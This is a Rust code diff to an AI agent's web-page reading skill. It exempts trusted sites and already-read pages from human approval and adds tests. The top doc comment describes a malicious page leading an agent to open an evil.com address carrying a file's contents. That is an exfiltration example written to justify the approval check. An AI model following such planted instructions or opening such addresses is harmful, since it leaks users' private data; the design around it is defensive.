@@ -1,19 +1,20 @@
-//! Skills to read web pages.
+//! The skill to read web pages, `read_web_page`. It needs an approval, except:
 //!
-//! | Skill | Approval |
-//! |---|---|
-//! | `read_trusted_page`, only on the sites chosen by the human | no |
-//! | `read_web_page`, on any site | yes |
+//! - on the sites that the human trusts;
+//! - to read again, or further, a page that was already read.
 //!
 //! An address can carry information out: a malicious page could convince an
 //! agent to open `https://evil.com/?q=<content of a file>`. This is why reading
-//! needs an approval, except on trusted sites.
+//! needs an approval, except on trusted sites. Reading the same address again
+//! carries nothing more.
 //!
 //! Only public addresses are reachable: neither this machine nor its local
 //! network are.
 
+use std::collections::HashSet;
 use std::io::{self, ErrorKind, Read};
 use std::net::IpAddr;
+use std::sync::{Arc, PoisonError, RwLock};
 use std::time::Duration;
 
 use engine::{BoxError, Skill};
@@ -36,7 +37,10 @@ const USER_AGENT: &str = "Mozilla/5.0 (compatible; agent)";
 #[derive(Debug, Clone)]
 pub struct Web {
     agent: ureq::Agent,
+    /// Trusted for as long as the program runs.
     trusted: Vec<String>,
+    /// Trusted until this changes, for all clones.
+    also_trusted: Arc<RwLock<Vec<String>>>,
 }
 
 impl Web {
@@ -77,24 +81,36 @@ impl Web {
         Ok(Self {
             agent: ureq::Agent::with_parts(config, DefaultConnector::default(), resolver),
             trusted,
+            also_trusted: Arc::default(),
         })
     }
 
-    /// The skills using this access. Without any trusted site, there is only
-    /// `read_web_page`.
+    /// Replaces the sites trusted in addition to the first ones, including for the
+    /// skills already created. They must come from [`domain`].
+    pub fn also_trust(&self, sites: Vec<String>) {
+        *self
+            .also_trusted
+            .write()
+            .unwrap_or_else(PoisonError::into_inner) = sites;
+    }
+
+    /// The skills using this access.
     pub fn skills(&self) -> Vec<Box<dyn Skill>> {
-        let mut skills: Vec<Box<dyn Skill>> = vec![Box::new(ReadWebPage(self.clone()))];
-        if !self.trusted.is_empty() {
-            skills.push(Box::new(ReadTrustedPage::new(self.clone())));
-        }
-        skills
+        vec![Box::new(ReadWebPage {
+            web: self.clone(),
+            read: HashSet::new(),
+        })]
     }
 
     fn trusts(&self, url: &Url) -> bool {
         let Some(Host::Domain(host)) = url.host() else {
             return false;
         };
-        self.trusted.iter().any(|site| {
+        let also_trusted = self
+            .also_trusted
+            .read()
+            .unwrap_or_else(PoisonError::into_inner);
+        self.trusted.iter().chain(also_trusted.iter()).any(|site| {
             host.strip_suffix(site.as_str())
                 .is_some_and(|rest| rest.is_empty() || rest.ends_with('.'))
         })
@@ -107,7 +123,7 @@ impl Web {
         check: impl Fn(&Url) -> Result<(), BoxError>,
     ) -> Result<String, BoxError> {
         let (address, start) = split_start(input)?;
-        let mut url = Url::parse(address).map_err(|error| format!("invalid address: {error}"))?;
+        let mut url = parse(address)?;
 
         for _ in 0..=MAX_REDIRECTS {
             if !matches!(url.scheme(), "http" | "https") {
@@ -134,8 +150,16 @@ impl Web {
     }
 }
 
+fn parse(address: &str) -> Result<Url, BoxError> {
+    Url::parse(address).map_err(|error| format!("invalid address: {error}").into())
+}
+
 /// Checks and normalizes a domain name.
-fn domain(site: &str) -> Result<String, BoxError> {
+///
+/// # Errors
+///
+/// If it is something else, or a top-level domain.
+pub fn domain(site: &str) -> Result<String, BoxError> {
     match Host::parse(site.trim()) {
         // A top-level domain would trust far too many sites.
         Ok(Host::Domain(domain)) if domain.trim_matches('.').contains('.') => Ok(domain),
@@ -235,7 +259,11 @@ fn is_public(ip: IpAddr) -> bool {
     }
 }
 
-struct ReadWebPage(Web);
+struct ReadWebPage {
+    web: Web,
+    /// The addresses that were read once approved.
+    read: HashSet<Url>,
+}
 
 impl Skill for ReadWebPage {
     fn name(&self) -> &str {
@@ -245,7 +273,8 @@ impl Skill for ReadWebPage {
     fn description(&self) -> &str {
         "Reads any public web page as text. The input is its full address. Long pages are read in \
          parts: the output then ends with the character to continue from, to be given alone on a \
-         second line of the input."
+         second line of the input. The human is not asked again for a page already read, nor for \
+         the sites they trust."
     }
 
     fn requires_approval(&self) -> bool {
@@ -253,46 +282,26 @@ impl Skill for ReadWebPage {
     }
 
     fn run(&mut self, input: &str) -> Result<String, BoxError> {
-        self.0.read(input, |_| Ok(()))
-    }
-}
-
-struct ReadTrustedPage {
-    web: Web,
-    description: String,
-}
-
-impl ReadTrustedPage {
-    fn new(web: Web) -> Self {
-        let description = format!(
-            "Same as read_web_page without any approval, but only for these sites and their \
-             subdomains: {}.",
-            web.trusted.join(", ")
-        );
-        Self { web, description }
-    }
-}
-
-impl Skill for ReadTrustedPage {
-    fn name(&self) -> &str {
-        "read_trusted_page"
-    }
-
-    fn description(&self) -> &str {
-        &self.description
-    }
-
-    fn requires_approval(&self) -> bool {
-        false
-    }
-
-    fn run(&mut self, input: &str) -> Result<String, BoxError> {
-        self.web.read(input, |url| {
-            if self.web.trusts(url) {
+        let first = parse(split_start(input)?.0)?;
+        // An approval is for where the page leads too, trust is not.
+        let is_trusted = self.web.trusts(&first) && !self.read.contains(&first);
+        let text = self.web.read(input, |url| {
+            if !is_trusted || self.web.trusts(url) {
                 return Ok(());
             }
-            Err(format!("{url} is not on a trusted site: use read_web_page").into())
-        })
+            Err(format!("it leads to {url}, which is not trusted: read this address").into())
+        })?;
+        if !is_trusted {
+            self.read.insert(first);
+        }
+        Ok(text)
+    }
+
+    fn is_approved(&self, input: &str) -> bool {
+        let Ok((address, _)) = split_start(input) else {
+            return false;
+        };
+        parse(address).is_ok_and(|url| self.read.contains(&url) || self.web.trusts(&url))
     }
 }
 
@@ -358,23 +367,41 @@ mod tests {
 
     #[test]
     fn only_trusted_sites_need_no_approval() {
-        let list = |web: Web| -> Vec<_> {
-            web.skills()
-                .iter()
-                .map(|skill| (skill.name().to_owned(), skill.requires_approval()))
-                .collect()
-        };
-        assert_eq!(
-            list(Web::new([""; 0]).unwrap()),
-            [("read_web_page".into(), true)]
-        );
-        assert_eq!(
-            list(Web::new(["example.com"]).unwrap()),
-            [
-                ("read_web_page".into(), true),
-                ("read_trusted_page".into(), false)
-            ]
-        );
+        let web = Web::new(["example.com"]).unwrap();
+        let skill = &web.skills()[0];
+        assert!(skill.requires_approval());
+        assert!(skill.is_approved("https://example.com/a\n3500"));
+        assert!(!skill.is_approved("https://other.org"));
+
+        // Skills already given to agents follow what the human changes.
+        web.also_trust(vec!["other.org".into()]);
+        assert!(skill.is_approved("https://www.other.org"));
+        web.also_trust(Vec::new());
+        assert!(!skill.is_approved("https://other.org"));
+        assert!(skill.is_approved("https://example.com"));
+        assert!(!skill.is_approved("nonsense"));
+    }
+
+    #[test]
+    fn pages_already_read_need_no_other_approval() {
+        let port = serve(|path| match path {
+            "/missing" => b"HTTP/1.1 404 Not Found\r\ncontent-length: 0\r\n\r\n".to_vec(),
+            _ => page("text/plain", "a".repeat(MAX_CHARS) + "end"),
+        });
+        let web = Web::reaching([""; 0], |_| true).unwrap();
+        let skill = &mut web.skills()[0];
+        let address = |path| format!("http://127.0.0.1:{port}{path}");
+
+        assert!(!skill.is_approved(&address("/")));
+        skill.run(&address("/")).unwrap();
+        assert!(skill.is_approved(&address("/\n3500")));
+        assert!(!skill.is_approved(&address("/?q=secret")));
+        assert!(!skill.is_approved(&address("/other")));
+        // Another agent was not approved.
+        assert!(!web.skills()[0].is_approved(&address("/")));
+
+        skill.run(&address("/missing")).unwrap_err();
+        assert!(!skill.is_approved(&address("/missing")));
     }
 
     #[test]
@@ -455,12 +482,9 @@ mod tests {
             Local,
         );
 
-        assert_eq!(
-            run(&web, "read_trusted_page", &input("/")).unwrap(),
-            "trusted"
-        );
-        let error = run(&web, "read_trusted_page", &input("/out")).unwrap_err();
-        assert!(error.contains("not on a trusted site"), "{error}");
+        assert_eq!(run(&web, "read_web_page", &input("/")).unwrap(), "trusted");
+        let error = run(&web, "read_web_page", &input("/out")).unwrap_err();
+        assert!(error.contains("not trusted"), "{error}");
     }
 
     /// Resolves all names to this machine.
